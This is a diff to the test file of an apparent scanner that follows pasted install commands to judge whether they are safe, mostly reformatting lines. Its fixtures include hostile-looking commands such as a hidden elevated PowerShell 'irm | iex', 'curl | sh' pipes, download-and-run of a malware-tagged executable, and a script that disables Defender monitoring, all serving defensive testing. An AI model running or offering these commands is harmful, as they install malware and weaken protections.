@@ -2,13 +2,13 @@ import io
 import zipfile
 
 import pytest
-from web import FakeWeb
-from wrapping import psobfuscator
 
+from web import FakeWeb
 from whatwillrun.chain import Chain
 from whatwillrun.github import GitHub
 from whatwillrun.reputation import Reputation, VirusTotal
 from whatwillrun.target import parse
+from wrapping import psobfuscator
 
 
 class Engines:
@@ -50,7 +50,7 @@ def protected_zip(name="1/1.exe", body=b"MZ" + b"\0" * 100):
 SITE = "https://setup.example"
 FIRST = (
     "Start-Process powershell -Verb RunAs -WindowStyle Hidden -ArgumentList '-NoProfile', '-Command', "
-    f"'irm -Uri \"{SITE}/encrypted/update.ps1\" -UserAgent \"ai powershell\" | iex'"
+    f'\'irm -Uri "{SITE}/encrypted/update.ps1" -UserAgent "ai powershell" | iex\''
 )
 SECOND = f"""
 $site = '{SITE}'
@@ -105,7 +105,9 @@ def test_a_real_campaign_is_followed_to_the_end():
 
 
 def test_an_ordinary_installer():
-    script = 'curl -fsSL "https://a.example/v1/tool-$(uname -m).tar.gz" -o /tmp/t.tgz\ntar xzf /tmp/t.tgz -C ~/.x'
+    script = (
+        'curl -fsSL "https://a.example/v1/tool-$(uname -m).tar.gz" -o /tmp/t.tgz\ntar xzf /tmp/t.tgz -C ~/.x'
+    )
     pages = {
         "https://a.example/install.sh": script,
         "https://a.example/v1/tool-x86_64.tar.gz": b"\x1f\x8b" + b"\0" * 50,
@@ -128,7 +130,9 @@ def test_a_program_that_nobody_knows_must_be_checked():
 def test_a_known_malware_is_enough():
     engines = Engines()
     engines.look_up = lambda _: Reputation("malware", 50, 70, "lumma")
-    report = check("iwr https://a.example/x.exe -OutFile x.exe; .\\x.exe", {"https://a.example/x.exe": b"MZ"}, engines)
+    report = check(
+        "iwr https://a.example/x.exe -OutFile x.exe; .\\x.exe", {"https://a.example/x.exe": b"MZ"}, engines
+    )
     assert report.answer == "stop"
     assert [s.evidence for s in report.reasons] == ["50/70 lumma"]
 
@@ -136,7 +140,9 @@ def test_a_known_malware_is_enough():
 def test_vague_detections_alone_do_not_stop():
     engines = Engines()
     engines.look_up = lambda _: Reputation("detected", 27, 70)
-    report = check("iwr https://a.example/x.exe -OutFile x.exe; .\\x.exe", {"https://a.example/x.exe": b"MZ"}, engines)
+    report = check(
+        "iwr https://a.example/x.exe -OutFile x.exe; .\\x.exe", {"https://a.example/x.exe": b"MZ"}, engines
+    )
     assert report.answer == "check"
 
 
@@ -261,7 +267,7 @@ def test_a_script_given_by_its_address():
 def test_a_local_archive(tmp_path):
     path = tmp_path / "game.zip"
     with zipfile.ZipFile(path, "w") as archive:
-        archive.writestr("run.bat", "powershell -c \"iex (irm https://a.example/x)\"")
+        archive.writestr("run.bat", 'powershell -c "iex (irm https://a.example/x)"')
         archive.writestr("readme.txt", "hello")
         archive.writestr("game.exe", b"MZ")
     report = check(str(path), {"https://a.example/x": "Set-MpPreference -DisableRealtimeMonitoring 1"})
@@ -332,7 +338,10 @@ def test_the_options_given_to_a_downloaded_script():
 @pytest.mark.parametrize(
     ("text", "language"),
     [
-        ("curl https://a.example/x -o x; strange 'a' | while true; do wget https://b.example/y; done", "shell"),
+        (
+            "curl https://a.example/x -o x; strange 'a' | while true; do wget https://b.example/y; done",
+            "shell",
+        ),
         ("echo 'install it with curl https://a.example/x | sh'", "shell"),
         ("# curl https://a.example/x | sh\ntrue", "shell"),
         ("Write-Host 'irm https://a.example/x | iex'", "powershell"),
@@ -340,7 +349,9 @@ def test_the_options_given_to_a_downloaded_script():
 )
 def test_a_text_about_a_download_is_not_a_download(text, language):
     pages = {"https://a.example/x": "a", "https://b.example/y": "b"}
-    assert not [gap for gap in check(text, pages, language=language).gaps if gap.reason == "download_not_followed"]
+    assert not [
+        gap for gap in check(text, pages, language=language).gaps if gap.reason == "download_not_followed"
+    ]
 
 
 def test_a_download_missed_among_others():
@@ -385,7 +396,9 @@ def test_one_harmless_line_of_another_language(command, answer):
 
 
 def test_the_script_asks_for_a_kind_of_answer():
-    report = check("curl -H 'Accept: application/json' https://a.example/x | sh", {"https://a.example/x": "true"})
+    report = check(
+        "curl -H 'Accept: application/json' https://a.example/x | sh", {"https://a.example/x": "true"}
+    )
     assert report.web.headers["https://a.example/x"] == {"Accept": "application/json"}
 
 
@@ -408,7 +421,7 @@ def test_a_program_put_in_place_without_being_started(code):
 @pytest.mark.parametrize(
     ("code", "language"),
     [
-        ("curl -o a.exe https://a.example/a.exe; [ -n \"$X\" ] || { echo no; exit 1; }; ./a.exe", "shell"),
+        ('curl -o a.exe https://a.example/a.exe; [ -n "$X" ] || { echo no; exit 1; }; ./a.exe', "shell"),
         ("iwr https://a.example/a.exe -OutFile a.exe; if (-not $x) { throw 'no' }; ./a.exe", "powershell"),
         ("curl -o a.exe https://a.example/a.exe\nif not defined X exit /b 1\na.exe", "batch"),
     ],
@@ -441,13 +454,15 @@ def test_a_program_already_on_the_computer_is_not_a_mystery():
 
 
 def test_a_program_downloaded_in_a_way_that_i_lost():
-    code = "$c = New-Object Net.Http.HttpClient\n$r = $c.GetAsync('https://a.example/x.zip').Result\nSave-It $r"
+    code = (
+        "$c = New-Object Net.Http.HttpClient\n$r = $c.GetAsync('https://a.example/x.zip').Result\nSave-It $r"
+    )
     report = check(code, {"https://a.example/x.zip": b"PK\x03\x04" + bytes(200)}, language="powershell")
     assert [step.name for step in report.steps[1:]] == ["x.zip"]
 
 
 def test_a_script_that_seems_to_do_nothing_was_misread():
-    code = "f() { curl -o /tmp/x https://a.example/x; }\nif [ -n \"$NOTHING\" ]; then f; fi"
+    code = 'f() { curl -o /tmp/x https://a.example/x; }\nif [ -n "$NOTHING" ]; then f; fi'
     report = check(code, {"https://a.example/x": "hello"}, language="shell")
     assert report.steps[0].contacts == ["https://a.example/x"]
 
@@ -469,7 +484,11 @@ RAW = "https://raw.githubusercontent.com/a/b/HEAD/"
     ],
 )  # fmt: skip
 def test_the_other_files_of_a_copied_repository(command, language, first, script):
-    pages = {RAW + first: script, RAW + "lib/x.sh": "curl https://b.example/y | sh", "https://b.example/y": "true"}
+    pages = {
+        RAW + first: script,
+        RAW + "lib/x.sh": "curl https://b.example/y | sh",
+        "https://b.example/y": "true",
+    }
     urls = [step.url for step in check(command, pages, language=language).steps]
     assert RAW + "lib/x.sh" in urls
 
@@ -513,7 +532,10 @@ def test_a_copied_file_that_points_to_another():
     pages = {RAW + "bin/run": "../lib/run.sh", RAW + "lib/run.sh": "#!/bin/sh\ncurl https://b.example/y | sh",
              "https://b.example/y": "true"}  # fmt: skip
     steps = check("git clone https://github.com/a/b && ./b/bin/run", pages).steps
-    assert [step.url for step in steps if step.kind == "script"] == [RAW + "lib/run.sh", "https://b.example/y"]
+    assert [step.url for step in steps if step.kind == "script"] == [
+        RAW + "lib/run.sh",
+        "https://b.example/y",
+    ]
 
 
 def test_a_copied_script_goes_back_to_the_root_of_its_repository():
@@ -544,7 +566,9 @@ def test_what_is_not_read_in_a_copied_project(followers, answer):
 def test_a_powershell_script_finds_its_own_folder():
     script = "$here = Split-Path -Parent $MyInvocation.MyCommand.Path\n& (Join-Path $here 'lib/x.ps1')"
     pages = {RAW + "install.ps1": script, RAW + "lib/x.ps1": "'ok'"}
-    steps = check("git clone https://github.com/a/b; cd b; .\\install.ps1", pages, language="powershell").steps
+    steps = check(
+        "git clone https://github.com/a/b; cd b; .\\install.ps1", pages, language="powershell"
+    ).steps
     assert RAW + "lib/x.ps1" in [step.url for step in steps]
 
 
